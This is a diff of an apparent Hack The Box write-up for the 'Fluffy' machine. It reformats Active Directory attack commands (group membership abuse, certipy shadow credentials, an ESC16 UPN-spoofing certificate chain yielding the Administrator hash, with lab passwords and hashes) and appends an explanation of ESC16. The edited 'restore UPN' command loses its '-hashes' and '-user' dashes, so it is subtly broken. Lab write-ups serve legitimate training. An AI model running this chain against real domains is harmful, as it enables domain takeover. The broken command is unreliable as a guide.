@@ -65,14 +65,10 @@ hashcat -m 5600 hash.txt /usr/share/wordlists/rockyou.txt
 ```bash
 # p.agila has GenericWrite over Service Accounts group
 # Add j.fleischman as member
-net rpc group addmem "Service Accounts" "j.fleischman" \
-  -U "fluffy.htb"/"p.agila"%"prometheusx-303" \
-  -S "DC01.fluffy.htb"
+net rpc group addmem "Service Accounts" "j.fleischman" -U "fluffy.htb"/"p.agila"%"prometheusx-303" -S "DC01.fluffy.htb"
 
 # Verify membership
-net rpc group members "Service Accounts" \
-  -U "fluffy.htb"/"p.agila"%"prometheusx-303" \
-  -S "DC01.fluffy.htb"
+net rpc group members "Service Accounts" -U "fluffy.htb"/"p.agila"%"prometheusx-303" -S "DC01.fluffy.htb"
 ```
 
 **Result:** `j.fleischman` now member of `Service Accounts`
@@ -85,10 +81,7 @@ net rpc group members "Service Accounts" \
 ```bash
 # Service Accounts has GenericWrite over ca_svc
 # certipy shadow auto handles full chain
-certipy shadow auto -u j.fleischman@fluffy.htb \
-  -p 'J0elTHEM4n1990!' \
-  -account ca_svc \
-  -dc-ip 10.129.8.202
+certipy shadow auto -u j.fleischman@fluffy.htb -p 'J0elTHEM4n1990!' -account ca_svc -dc-ip 10.129.8.202
 ```
 
 **Result:**
@@ -100,10 +93,7 @@ certipy shadow auto -u j.fleischman@fluffy.htb \
 ## 4. ADCS Enumeration
 
 ```bash
-certipy-ad find -u ca_svc@fluffy.htb \
-  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
-  -dc-ip 10.129.8.202 \
-  -vulnerable -stdout
+certipy-ad find -u ca_svc@fluffy.htb -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 -dc-ip 10.129.8.202 -vulnerable -stdout
 ```
 
 **Findings:**
@@ -123,33 +113,17 @@ certipy-ad find -u ca_svc@fluffy.htb \
 
 ```bash
 # Step 1 — Spoof ca_svc UPN to administrator
-certipy-ad account -u 'ca_svc@fluffy.htb' \
-  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
-  -dc-ip 10.129.8.202 \
-  -user 'ca_svc' \
-  -upn 'administrator@fluffy.htb' update
+certipy-ad account -u 'ca_svc@fluffy.htb' -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 -dc-ip 10.129.8.202 -user 'ca_svc' -upn 'administrator@fluffy.htb' update
 
 # Step 2 — Request cert as ca_svc (SAN embeds administrator@fluffy.htb)
 export KRB5CCNAME=ca_svc.ccache
-certipy-ad req -u 'ca_svc@fluffy.htb' \
-  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
-  -dc-ip 10.129.8.202 \
-  -target DC01.fluffy.htb \
-  -ca 'fluffy-DC01-CA' \
-  -template 'User' -k
+certipy-ad req -u 'ca_svc@fluffy.htb' -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 -dc-ip 10.129.8.202 -target DC01.fluffy.htb -ca 'fluffy-DC01-CA' -template 'User' -k
 
 # Step 3 — RESTORE UPN (do this before auth!)
-certipy-ad account -u 'ca_svc@fluffy.htb' \
-  -hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 \
-  -dc-ip 10.129.8.202 \
-  -user 'ca_svc' \
-  -upn 'ca_svc@fluffy.htb' update
+certipy-ad account -u 'ca_svc@fluffy.htb' hashes :ca0f4f9e9eb8a092addf53bb03fc98c8 -dc-ip 10.129.8.202 user 'ca_svc' -upn 'ca_svc@fluffy.htb' update
 
 # Step 4 — Authenticate with cert to get Administrator NT hash
-certipy-ad auth -pfx administrator.pfx \
-  -dc-ip 10.129.8.202 \
-  -username administrator \
-  -domain fluffy.htb
+certipy-ad auth -pfx administrator.pfx -dc-ip 10.129.8.202 -username administrator -domain fluffy.htb
 ```
 
 **Result:** `administrator` NT hash
@@ -191,7 +165,7 @@ administrator.pfx (SAN: administrator@fluffy.htb)
         │
         │  certipy auth → PKINIT
         ▼
-Administrator NT hash → PWNED
+Administrator NT hash
 ```
 
 ---
@@ -200,3 +174,45 @@ Administrator NT hash → PWNED
 
 > Always restore the spoofed account's UPN **before** running `certipy auth`.
 > The KDC cannot resolve a cert to a user if two accounts share the same UPN.
+
+
+## What is ESC16?
+
+ESC16 is an Active Directory Certificate Services (AD CS) misconfiguration where a certificate authority (CA) disables the SID security extension for every certificate it issues. That extension normally carries the security identifier (SID) of the AD account the certificate was issued to. A domain controller can use it to verify which account is signing in
+
+
+## What can it do?
+
+ESC16 refers to a configuration flaw in Active Directory Certificate Services (AD CS) where the Certificate Authority (CA) is set to omit the szOID_NTDS_CA_SECURITY_EXT extension (OID: 1.3.6.1.4.1.311.25.2) from all issued certificates. This extension, introduced in recent Windows updates, plays a crucial role in securely binding certificates to user or computer accounts through their unique Security Identifiers (SIDs).
+
+The misconfiguration occurs when this OID is added to the CA’s DisableExtensionList registry key, located at:
+
+```
+HKEY_LOCAL_MACHINE\SYSTEM\CurrentControlSet\Services\CertSvc\Configuration\<CA-Name>\PolicyModules\<PolicyModuleName>
+```
+
+When configured this way, the CA issues certificates without embedding the SID-based security extension. As a result, all templates published by this CA behave as though they explicitly disable the use of secure SID mappings, significantly weakening certificate-based authentication.
+
+If Domain Controllers are not enforcing strict certificate mapping — specifically, if the StrongCertificateBindingEnforcement registry value is not set to 2 (Full Enforcement mode)—they fall back to older, less secure mapping techniques. These methods often rely on values like the User Principal Name (UPN) or DNS name found in the Subject Alternative Name (SAN) field of the certificate.
+
+This weakened validation process creates an attack path where a low-privileged user can request a certificate impersonating a privileged account, bypassing SID-based verification and potentially escalating privileges within the Active Directory environment.
+
+Understanding szOID_NTDS_CA_SECURITY_EXT (OID: 1.3.6.1.4.1.311.25.2)
+
+The szOID_NTDS_CA_SECURITY_EXT extension (OID: 1.3.6.1.4.1.311.25.2) is a security feature used in Active Directory Certificate Services (AD CS). Internally referenced as szOID_NTDS_CA_SECURITY_EXT<12>, this extension is designed to embed the objectSid of the associated Active Directory object into the certificate being issued.
+
+This extension is only considered by the Certificate Authority (CA) if the certificate template has the CT_FLAG_ENROLLEE_SUPPLIES_SUBJECT flag enabled. It allows the CA to construct subject information for a certificate using data tied directly to an AD object, ensuring stronger identity binding.
+
+Understanding StrongCertificateBindingEnforcement and Its Impact When Not Configured
+
+The StrongCertificateBindingEnforcement registry setting governs how strictly a domain controller validates the binding between a certificate and its associated Active Directory object during authentication. This mechanism is crucial for mitigating certificate-based impersonation attacks, particularly in environments impacted by misconfigurations like ESC16.
+
+
+Modes of Enforcement
+
+Compatibility Mode (default until February 2025)
+When the May 10, 2022 security update is installed, domain controllers operate in Compatibility mode by default. In this mode, they continue to accept weaker, legacy certificate mappings — such as relying on the User Principal Name (UPN) or DNS name in the Subject Alternative Name — even if strong certificate mapping data is missing.
+
+
+Full Enforcement Mode (starting February 2025)
+Beginning February 2025, domain controllers will default to Full Enforcement mode if the StrongCertificateBindingEnforcementregistry key is not explicitly configured. In this mode, only certificates containing valid strong mapping attributes will be accepted for authentication. If a certificate lacks the required attributes, authentication will be denied.
